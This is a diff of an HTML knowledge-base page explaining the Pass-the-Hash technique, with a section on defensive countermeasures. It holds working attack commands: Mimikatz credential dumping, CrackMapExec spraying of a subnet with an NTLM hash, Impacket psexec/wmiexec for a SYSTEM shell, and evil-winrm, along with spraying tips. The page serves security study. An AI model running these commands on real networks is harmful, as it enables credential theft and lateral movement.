@@ -3,11 +3,11 @@
 "http://www.w3.org/TR/xhtml1/DTD/xhtml1-strict.dtd">
 <html xmlns="http://www.w3.org/1999/xhtml" lang="en" xml:lang="en">
 <head>
-<!-- 2026-07-30 Thu 22:25 -->
+<!-- 2026-08-07 Fri 15:48 -->
 <meta http-equiv="Content-Type" content="text/html;charset=utf-8" />
 <meta name="viewport" content="width=device-width, initial-scale=1" />
 <title>Pass-the-Hash</title>
-<meta name="author" content="Gregory Hugaerts" />
+<meta name="author" content="termux" />
 <meta name="generator" content="Org Mode" />
 <link rel="stylesheet" href="style.css" type="text/css"/>
 <style type='text/css'>
@@ -860,24 +860,6 @@ pre {
 </head>
 <body>
 <div id="preamble" class="status">
-<div id='generated-header' class='generated'><header>
- <nav>
-<a class='nav-title'href='/index.html' >
-Gregory Hugaerts
-</a>
-<input id='nav-toggle-top' class='nav-toggle' type='checkbox'>
-<label class='nav-button' for='nav-toggle-top'><span/></label>
-<div class='separator menu-sep'></div>
-<ul class='nav-list'>
-<li class='nav-item'>
-<a class='nav-link' href='/index.html'>
-Knowledge Base</a>
-</li>
-</ul>
-<div class='separator'></div>
-</nav>
-</header>
-</div>
 <div id='view-controls'><div id='toggle-mode' title='Mode'>&#9788;</div><div id='goto-top' title='Top'>&#8963;</div><div id='toggle-toc' title='Contents'>&#9776;</div></div>
 </div>
 <div id="content" class="content">
@@ -886,18 +868,18 @@ Knowledge Base</a>
 <h2>Table of Contents</h2>
 <div id="text-table-of-contents" role="doc-toc">
 <ul>
-<li><a href="#org4b37856">Why it is Effective</a></li>
-<li><a href="#orgfe7db03">Defensive Countermeasures</a></li>
-<li><a href="#orgaf161b0">Examples</a>
+<li><a href="#org4026720">Why it is Effective</a></li>
+<li><a href="#orgf5da5d9">Defensive Countermeasures</a></li>
+<li><a href="#org87400bc">Examples</a>
 <ul>
-<li><a href="#org7f3f161">1. Extracting the Hash</a></li>
-<li><a href="#orgbf9f699">2. Passing the Hash with CrackMapExec</a></li>
-<li><a href="#orgd5c87f4">3. Spawning a Shell (Impacket)</a></li>
-<li><a href="#org8175341">4. Pass-the-Hash with evil-winrm</a></li>
+<li><a href="#orgba42e11">1. Extracting the Hash</a></li>
+<li><a href="#org161aabc">2. Passing the Hash with CrackMapExec</a></li>
+<li><a href="#orgd245892">3. Spawning a Shell (Impacket)</a></li>
+<li><a href="#org60ce08b">4. Pass-the-Hash with evil-winrm</a></li>
 </ul>
 </li>
-<li><a href="#org62cc8d9">Choosing a Tool</a></li>
-<li><a href="#org4f78007">Tips</a></li>
+<li><a href="#org33a8a4a">Choosing a Tool</a></li>
+<li><a href="#orgf7b10bf">Tips</a></li>
 </ul>
 </div>
 </div>
@@ -926,9 +908,9 @@ Related: <a href="20260314T005731--mimikatz__cybersecurity_tool.html">Mimikatz</
          <a href="20260327T190647--active-directory__concept.html">Active Directory</a>
          <a href="20260213T071359--bloodhound__cybersecurity_tool.html">BloodHound</a>
 </p>
-<div id="outline-container-org4b37856" class="outline-2">
-<h2 id="org4b37856">Why it is Effective</h2>
-<div class="outline-text-2" id="text-org4b37856">
+<div id="outline-container-org4026720" class="outline-2">
+<h2 id="org4026720">Why it is Effective</h2>
+<div class="outline-text-2" id="text-org4026720">
 <ul class="org-ul">
 <li><b>No Cracking Required:</b> Attackers don't need to spend time or computing power trying to "crack" the hash back into a password.</li>
 <li><b>SSO Convenience:</b> Because Windows uses Single Sign-On (SSO) features, hashes for multiple users (including Domain Admins) are often cached in the memory of workstations they have logged into.</li>
@@ -936,9 +918,9 @@ Related: <a href="20260314T005731--mimikatz__cybersecurity_tool.html">Mimikatz</
 </ul>
 </div>
 </div>
-<div id="outline-container-orgfe7db03" class="outline-2">
-<h2 id="orgfe7db03">Defensive Countermeasures</h2>
-<div class="outline-text-2" id="text-orgfe7db03">
+<div id="outline-container-orgf5da5d9" class="outline-2">
+<h2 id="orgf5da5d9">Defensive Countermeasures</h2>
+<div class="outline-text-2" id="text-orgf5da5d9">
 <ul class="org-ul">
 <li><b>Restricted Admin Groups:</b> Limiting where administrators can log in to prevent their hashes from being cached on high-risk machines.</li>
 <li><b>LSA Protection &amp; Credential Guard:</b> Modern Windows features that isolate the process (LSASS) where these hashes are stored.</li>
@@ -948,28 +930,28 @@ Related: <a href="20260314T005731--mimikatz__cybersecurity_tool.html">Mimikatz</
 <hr />
 </div>
 </div>
-<div id="outline-container-orgaf161b0" class="outline-2">
-<h2 id="orgaf161b0">Examples</h2>
-<div class="outline-text-2" id="text-orgaf161b0">
+<div id="outline-container-org87400bc" class="outline-2">
+<h2 id="org87400bc">Examples</h2>
+<div class="outline-text-2" id="text-org87400bc">
 </div>
-<div id="outline-container-org7f3f161" class="outline-3">
-<h3 id="org7f3f161">1. Extracting the Hash</h3>
-<div class="outline-text-3" id="text-org7f3f161">
+<div id="outline-container-orgba42e11" class="outline-3">
+<h3 id="orgba42e11">1. Extracting the Hash</h3>
+<div class="outline-text-3" id="text-orgba42e11">
 <p>
 Before passing a hash, an attacker must first harvest it. This is commonly done using Mimikatz on a compromised machine where they have administrative rights.
 </p>
 
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>POWERSHELL</span><button class='copyBtn' name=btn_35c24c4f96d3415da23de04cc20407f0>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>POWERSHELL</span><button class='copyBtn' name=btn_6694f099f1e64751bccd001e6b2bb751>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_35c24c4f96d3415da23de04cc20407f0=document.querySelector('button[name=btn_35c24c4f96d3415da23de04cc20407f0]');
-copyBtnbtn_35c24c4f96d3415da23de04cc20407f0.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`# Using Mimikatz to dump NTLM hashes from memory\nsekurlsa::logonpasswords\n`);copyBtnbtn_35c24c4f96d3415da23de04cc20407f0.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_35c24c4f96d3415da23de04cc20407f0.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_6694f099f1e64751bccd001e6b2bb751=document.querySelector('button[name=btn_6694f099f1e64751bccd001e6b2bb751]');
+copyBtnbtn_6694f099f1e64751bccd001e6b2bb751.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`# Using Mimikatz to dump NTLM hashes from memory\nsekurlsa::logonpasswords\n`);copyBtnbtn_6694f099f1e64751bccd001e6b2bb751.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_6694f099f1e64751bccd001e6b2bb751.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
-<pre class="src src-powershell"># Using Mimikatz to dump NTLM hashes from memory
-sekurlsa::logonpasswords
+<pre class="src src-powershell"><span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">Using Mimikatz to dump NTLM hashes from memory
+</span>sekurlsa::logonpasswords
 </pre>
 </div></div>
 
@@ -986,19 +968,19 @@ dump on a compromised host.
 </p>
 </div>
 </div>
-<div id="outline-container-orgbf9f699" class="outline-3">
-<h3 id="orgbf9f699">2. Passing the Hash with CrackMapExec</h3>
-<div class="outline-text-3" id="text-orgbf9f699">
+<div id="outline-container-org161aabc" class="outline-3">
+<h3 id="org161aabc">2. Passing the Hash with CrackMapExec</h3>
+<div class="outline-text-3" id="text-org161aabc">
 <p>
 CrackMapExec (CME) is a popular tool for lateral movement. An attacker can use the captured hash to see if it works on other machines in the network.
 </p>
 
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_f4dcd81d2aa64b22ac81061a44743f3a>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_b83035e8c9554f148c68e7a509250300>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_f4dcd81d2aa64b22ac81061a44743f3a=document.querySelector('button[name=btn_f4dcd81d2aa64b22ac81061a44743f3a]');
-copyBtnbtn_f4dcd81d2aa64b22ac81061a44743f3a.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`# Attempt to authenticate to an entire subnet using the Administrator hash\ncme smb 192.168.1.0/24 -u Administrator -H 2b5762c448386345672224090018678d\n\n# Confirm which hosts accepted the hash before attempting further action\ncme smb 192.168.1.0/24 -u Administrator -H 2b5762c448386345672224090018678d --shares\n`);copyBtnbtn_f4dcd81d2aa64b22ac81061a44743f3a.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_f4dcd81d2aa64b22ac81061a44743f3a.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_b83035e8c9554f148c68e7a509250300=document.querySelector('button[name=btn_b83035e8c9554f148c68e7a509250300]');
+copyBtnbtn_b83035e8c9554f148c68e7a509250300.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`# Attempt to authenticate to an entire subnet using the Administrator hash\ncme smb 192.168.1.0/24 -u Administrator -H 2b5762c448386345672224090018678d\n\n# Confirm which hosts accepted the hash before attempting further action\ncme smb 192.168.1.0/24 -u Administrator -H 2b5762c448386345672224090018678d --shares\n`);copyBtnbtn_b83035e8c9554f148c68e7a509250300.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_b83035e8c9554f148c68e7a509250300.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
@@ -1011,19 +993,19 @@ let res = copyTextToClipboard(`# Attempt to authenticate to an entire subnet usi
 </div></div>
 </div>
 </div>
-<div id="outline-container-orgd5c87f4" class="outline-3">
-<h3 id="orgd5c87f4">3. Spawning a Shell (Impacket)</h3>
-<div class="outline-text-3" id="text-orgd5c87f4">
+<div id="outline-container-orgd245892" class="outline-3">
+<h3 id="orgd245892">3. Spawning a Shell (Impacket)</h3>
+<div class="outline-text-3" id="text-orgd245892">
 <p>
 Using the Impacket library, an attacker can get a full command-line shell on a remote target using only the hash.
 </p>
 
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_c3c25462769d4e96b7e8fb9e01605e18>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_bcdc1895752d445bb53c926b4ed34c5e>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_c3c25462769d4e96b7e8fb9e01605e18=document.querySelector('button[name=btn_c3c25462769d4e96b7e8fb9e01605e18]');
-copyBtnbtn_c3c25462769d4e96b7e8fb9e01605e18.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`# Using psexec.py to gain a SYSTEM shell on a remote target\npython3 psexec.py -hashes :2b5762c448386345672224090018678d Administrator@192.168.1.50\n\n# wmiexec.py — quieter alternative, doesn't drop a service binary\n# to disk the way psexec.py does\npython3 wmiexec.py -hashes :2b5762c448386345672224090018678d Administrator@192.168.1.50\n`);copyBtnbtn_c3c25462769d4e96b7e8fb9e01605e18.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_c3c25462769d4e96b7e8fb9e01605e18.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_bcdc1895752d445bb53c926b4ed34c5e=document.querySelector('button[name=btn_bcdc1895752d445bb53c926b4ed34c5e]');
+copyBtnbtn_bcdc1895752d445bb53c926b4ed34c5e.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`# Using psexec.py to gain a SYSTEM shell on a remote target\npython3 psexec.py -hashes :2b5762c448386345672224090018678d Administrator@192.168.1.50\n\n# wmiexec.py — quieter alternative, doesn't drop a service binary\n# to disk the way psexec.py does\npython3 wmiexec.py -hashes :2b5762c448386345672224090018678d Administrator@192.168.1.50\n`);copyBtnbtn_bcdc1895752d445bb53c926b4ed34c5e.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_bcdc1895752d445bb53c926b4ed34c5e.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
@@ -1037,20 +1019,20 @@ let res = copyTextToClipboard(`# Using psexec.py to gain a SYSTEM shell on a rem
 </div></div>
 </div>
 </div>
-<div id="outline-container-org8175341" class="outline-3">
-<h3 id="org8175341">4. Pass-the-Hash with evil-winrm</h3>
-<div class="outline-text-3" id="text-org8175341">
+<div id="outline-container-org60ce08b" class="outline-3">
+<h3 id="org60ce08b">4. Pass-the-Hash with evil-winrm</h3>
+<div class="outline-text-3" id="text-org60ce08b">
 <p>
 If WinRM is available on the target, evil-winrm accepts a hash
 directly rather than requiring a plaintext password.
 </p>
 
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_aa1ec158323542358c1fdcfab6ad539d>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_5b5c08d96b684e5ba3b3a97e06d7a13b>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_aa1ec158323542358c1fdcfab6ad539d=document.querySelector('button[name=btn_aa1ec158323542358c1fdcfab6ad539d]');
-copyBtnbtn_aa1ec158323542358c1fdcfab6ad539d.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`evil-winrm -i 192.168.1.50 -u Administrator -H 2b5762c448386345672224090018678d\n`);copyBtnbtn_aa1ec158323542358c1fdcfab6ad539d.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_aa1ec158323542358c1fdcfab6ad539d.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_5b5c08d96b684e5ba3b3a97e06d7a13b=document.querySelector('button[name=btn_5b5c08d96b684e5ba3b3a97e06d7a13b]');
+copyBtnbtn_5b5c08d96b684e5ba3b3a97e06d7a13b.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`evil-winrm -i 192.168.1.50 -u Administrator -H 2b5762c448386345672224090018678d\n`);copyBtnbtn_5b5c08d96b684e5ba3b3a97e06d7a13b.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_5b5c08d96b684e5ba3b3a97e06d7a13b.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
@@ -1060,9 +1042,9 @@ let res = copyTextToClipboard(`evil-winrm -i 192.168.1.50 -u Administrator -H 2b
 </div>
 </div>
 </div>
-<div id="outline-container-org62cc8d9" class="outline-2">
-<h2 id="org62cc8d9">Choosing a Tool</h2>
-<div class="outline-text-2" id="text-org62cc8d9">
+<div id="outline-container-org33a8a4a" class="outline-2">
+<h2 id="org33a8a4a">Choosing a Tool</h2>
+<div class="outline-text-2" id="text-org33a8a4a">
 <table border="2" cellspacing="0" cellpadding="6" rules="groups" frame="hsides">
 
 
@@ -1108,9 +1090,9 @@ let res = copyTextToClipboard(`evil-winrm -i 192.168.1.50 -u Administrator -H 2b
 </table>
 </div>
 </div>
-<div id="outline-container-org4f78007" class="outline-2">
-<h2 id="org4f78007">Tips</h2>
-<div class="outline-text-2" id="text-org4f78007">
+<div id="outline-container-orgf7b10bf" class="outline-2">
+<h2 id="orgf7b10bf">Tips</h2>
+<div class="outline-text-2" id="text-orgf7b10bf">
 <ul class="org-ul">
 <li>Spray with CrackMapExec across the whole subnet first to identify
 which hosts accept the hash before committing to a specific
@@ -1134,20 +1116,6 @@ the full chain</li>
 </div>
 </div>
 <div id="postamble" class="status">
-<div id='generated-footer' class='generated'><footer>
- <nav>
-<div class='separator'></div>
-<a class='nav-author'href='https://gregoryhugaerts.github.io' >
-gregoryhugaerts.github.io
-</a>
-<input id='nav-toggle-bot' class='nav-toggle' type='checkbox'>
-<label class='nav-button' for='nav-toggle-bot'><span/></label>
-<div class='separator menu-sep'></div>
-<ul class='nav-list'>
-</ul>
-</nav>
-</footer>
-</div>
 <script type="text/javascript">
 <!--/*--><![CDATA[/*><!--*/
 if (!document.cookie.split('; ').find(r => r.startsWith('mode'))) {
@@ -1155,7 +1123,6 @@ document.cookie = 'mode=dark'
 }
 document.cookie = 'light=modus-operandi-tinted'
 document.cookie = 'dark=modus-vivendi-tinted'
-document.cookie = 'options=collapsing:t__src-lang:t';
 /*
 ;; nice-org-html.js
 ;;==============================================================================
